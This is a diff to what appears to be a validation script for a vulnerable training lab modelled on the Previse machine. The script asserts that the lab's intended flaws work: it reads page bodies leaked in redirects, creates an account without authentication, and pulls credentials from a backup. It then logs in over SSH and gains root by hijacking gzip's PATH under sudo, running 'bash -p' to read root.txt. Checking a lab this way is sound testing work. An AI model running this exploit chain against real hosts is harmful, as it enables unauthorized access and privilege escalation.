@@ -40,6 +40,48 @@ def wait_for_http():
 def main():
     wait_for_http()
 
+    # The original application emits 302 responses while continuing to render
+    # several protected page bodies. Accounts is the consequential write boundary.
+    nav = requests.get(BASE + "/nav.php", allow_redirects=False, timeout=10)
+    assert nav.status_code == 200
+    assert "accounts.php" in nav.text and "files.php" in nav.text
+
+    anonymous_pages = {
+        "/index.php": "Previse File Hosting",
+        "/accounts.php": "Add New Account",
+        "/files.php": "Uploaded Files",
+        "/status.php": "Website Status",
+        "/file_logs.php": "Request Log Data",
+    }
+    anonymous_responses = {}
+    for route, marker in anonymous_pages.items():
+        response = requests.get(BASE + route, allow_redirects=False, timeout=10)
+        assert response.status_code == 302, (route, response.status_code)
+        assert response.headers.get("Location", "").endswith("login.php"), route
+        assert marker in response.text, f"{route} did not preserve its original response body"
+        anonymous_responses[route] = response
+
+    accounts_response = anonymous_responses["/accounts.php"]
+    assert HTTP_RESPONSE_FLAG in accounts_response.text
+    anonymous_files = anonymous_responses["/files.php"]
+    assert "siteBackup.zip" in anonymous_files.text
+    backup_match = re.search(r'href="download.php\?file=(\d+)">siteBackup\.zip</a>', anonymous_files.text)
+    assert backup_match, "siteBackup.zip is not listed in the pre-authentication response"
+    denied_download = requests.get(
+        BASE + "/download.php",
+        params={"file": backup_match.group(1)},
+        allow_redirects=False,
+        timeout=10,
+    )
+    assert denied_download.status_code == 302 and denied_download.text == ""
+    denied_log_export = requests.post(
+        BASE + "/logs.php",
+        data={"delim": "comma"},
+        allow_redirects=False,
+        timeout=10,
+    )
+    assert denied_log_export.status_code == 302 and denied_log_export.text == ""
+
     # A normal failed login must remain a failed login.
     invalid = requests.post(
         BASE + "/login.php",
@@ -50,14 +92,23 @@ def main():
     assert invalid.status_code == 200
     assert "Invalid Username or Password" in invalid.text
 
-    # Execute After Redirect: inspect the original 302 response and its body.
-    unauth = requests.get(BASE + "/accounts.php", allow_redirects=False, timeout=10)
-    assert unauth.status_code == 302
-    assert unauth.headers.get("Location", "").endswith("login.php")
-    assert "Add New Account" in unauth.text
-    assert HTTP_RESPONSE_FLAG in unauth.text, "protected 302 response did not disclose its review Flag"
+    # Invalid account submissions are rejected, while the original missing
+    # termination still allows the intended unauthenticated account-creation path.
+    mismatch = requests.post(
+        BASE + "/accounts.php",
+        data={"username": "ttpmismatch", "password": "samepass1", "confirm": "different1"},
+        allow_redirects=False,
+        timeout=10,
+    )
+    assert mismatch.status_code == 302 and "passwords do not match" in mismatch.text.lower()
+    invalid_username = requests.post(
+        BASE + "/accounts.php",
+        data={"username": "bad", "password": "webtest123", "confirm": "webtest123"},
+        allow_redirects=False,
+        timeout=10,
+    )
+    assert invalid_username.status_code == 302 and "Usernames must be" in invalid_username.text
 
-    # The same missing termination lets an unauthenticated POST create an account.
     created = requests.post(
         BASE + "/accounts.php",
         data={"username": "ttpwebtest", "password": "webtest123", "confirm": "webtest123"},
@@ -66,6 +117,13 @@ def main():
     )
     assert created.status_code == 302
     assert "Success! User was added!" in created.text
+    duplicate = requests.post(
+        BASE + "/accounts.php",
+        data={"username": "ttpwebtest", "password": "webtest123", "confirm": "webtest123"},
+        allow_redirects=False,
+        timeout=10,
+    )
+    assert duplicate.status_code == 302 and "Username is already taken" in duplicate.text
 
     session = requests.Session()
     login = session.post(
@@ -77,8 +135,16 @@ def main():
     assert login.status_code == 302
     assert session.cookies.get("PHPSESSID")
 
+    home_page = session.get(BASE + "/index.php", timeout=10)
+    assert home_page.status_code == 200 and "Previse File Hosting" in home_page.text
+    assert "href=\"/files.php\"" in home_page.text
+    accounts_page = session.get(BASE + "/accounts.php", timeout=10)
+    assert accounts_page.status_code == 200 and "Add New Account" in accounts_page.text
+
     status_page = session.get(BASE + "/status.php", timeout=10)
     assert status_page.status_code == 200 and "Website Status" in status_page.text
+    assert "There are <strong>2</strong> registered admins" in status_page.text
+    assert "There are <strong>1</strong> uploaded files" in status_page.text
     log_page = session.get(BASE + "/file_logs.php", timeout=10)
     assert log_page.status_code == 200 and "Request Log Data" in log_page.text
     assert all(value in log_page.text for value in ('value="comma"', 'value="space"', 'value="tab"'))
@@ -99,6 +165,23 @@ def main():
     not_executable = requests.get(BASE + "/proof.php", timeout=10)
     assert not_executable.status_code == 404
 
+    disposable_upload = session.post(
+        BASE + "/files.php",
+        files={"userData": ("delete-me.txt", b"ordinary-delete-check", "text/plain")},
+        timeout=15,
+    )
+    assert disposable_upload.status_code == 200 and "File successfully uploaded" in disposable_upload.text
+    disposable_page = session.get(BASE + "/files.php", timeout=10).text
+    disposable_match = re.search(r'href="download.php\?file=(\d+)">delete-me\.txt</a>', disposable_page)
+    assert disposable_match, "ordinary upload is not listed"
+    delete_result = session.post(
+        BASE + "/files.php",
+        data={"del": disposable_match.group(1)},
+        timeout=10,
+    )
+    assert "Success! File was deleted!" in delete_result.text
+    assert "delete-me.txt" not in session.get(BASE + "/files.php", timeout=10).text
+
     # The protected site backup is an ordinary downloadable database record.
     page = session.get(BASE + "/files.php", timeout=10).text
     backup_match = re.search(r'href="download.php\?file=(\d+)">siteBackup\.zip</a>', page)
@@ -109,6 +192,14 @@ def main():
     deleted = session.post(BASE + "/files.php", data={"del": protected_id}, timeout=10)
     assert "protected from deletion" in deleted.text
     with zipfile.ZipFile(BytesIO(backup.content)) as archive:
+        archive_names = {name.removeprefix("./").rstrip("/") for name in archive.namelist()}
+        expected_sources = {
+            "accounts.php", "config.php", "download.php", "file_logs.php", "files.php",
+            "footer.php", "header.php", "index.php", "login.php", "logout.php",
+            "logs.php", "nav.php", "status.php",
+        }
+        assert expected_sources.issubset(archive_names), "site backup is missing original application pages"
+        assert "siteBackup.zip" not in archive_names, "backup archive must not recursively include itself"
         config = archive.read("config.php").decode("utf-8")
         assert DB_PASSWORD in config
         assert "function connectDB" in config
@@ -116,9 +207,15 @@ def main():
         deployment_note = archive.read("deployment-notes.txt").decode("utf-8")
         assert BACKUP_FLAG in deployment_note, "backup archive deployment note Flag is missing"
 
-    # The ordinary log export works before testing the vulnerable parameter boundary.
-    normal_export = session.post(BASE + "/logs.php", data={"delim": "comma"}, timeout=15)
-    assert normal_export.status_code == 200 and b"ttpwebtest" in normal_export.content
+    # All supported log-export formats work before testing the vulnerable parameter boundary.
+    for delimiter, separator in (("comma", b","), ("space", b" "), ("tab", b"\t")):
+        normal_export = session.post(
+            BASE + "/logs.php",
+            data={"delim": delimiter},
+            timeout=15,
+        )
+        assert normal_export.status_code == 200 and b"ttpwebtest" in normal_export.content
+        assert separator in normal_export.content, f"{delimiter} export did not use its selected delimiter"
 
     # Real PHP exec() command injection executes as www-data. Use the actual
     # writable log-output path; the webroot itself is deliberately root-owned.
@@ -199,9 +296,15 @@ def main():
         password=TRAINING_PASSWORD,
         timeout=10,
     )
-    _, stdout, stderr = ssh.exec_command("cat /home/m4lwhere/user.txt", timeout=10)
-    user_flag = stdout.read().decode().strip()
-    assert user_flag == USER_FLAG, stderr.read().decode()
+    _, stdout, stderr = ssh.exec_command(
+        "cat /home/m4lwhere/user.txt && stat -c '%U:%G:%a' /home/m4lwhere/user.txt && "
+        "if test -r /root/root.txt; then echo root-readable; else echo root-denied; fi",
+        timeout=10,
+    )
+    user_result = stdout.read().decode().splitlines()
+    assert user_result[0] == USER_FLAG, stderr.read().decode()
+    assert user_result[1] == "m4lwhere:m4lwhere:400", user_result
+    assert user_result[2] == "root-denied", user_result
 
     # The sudo-authorized backup script resolves gzip through the preserved PATH.
     command = (
@@ -211,12 +314,13 @@ def main():
         "export PATH=/home/m4lwhere/pathbin:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin && "
         "printf '%s\\n' '" + TRAINING_PASSWORD + "' | "
         "sudo -S /opt/scripts/access_backup.sh >/tmp/backup.log 2>&1 && "
-        "/bin/bash -p -c 'cat /root/root.txt'"
+        "/bin/bash -p -c 'id -u; cat /root/root.txt'"
     )
     _, stdout, stderr = ssh.exec_command(command, timeout=30)
-    root_flag = stdout.read().decode().strip()
+    root_result = stdout.read().decode().splitlines()
     error = stderr.read().decode()
-    assert root_flag == ROOT_FLAG, error
+    assert root_result[0] == "0", root_result
+    assert root_result[1] == ROOT_FLAG, error
     ssh.close()
 
     print(
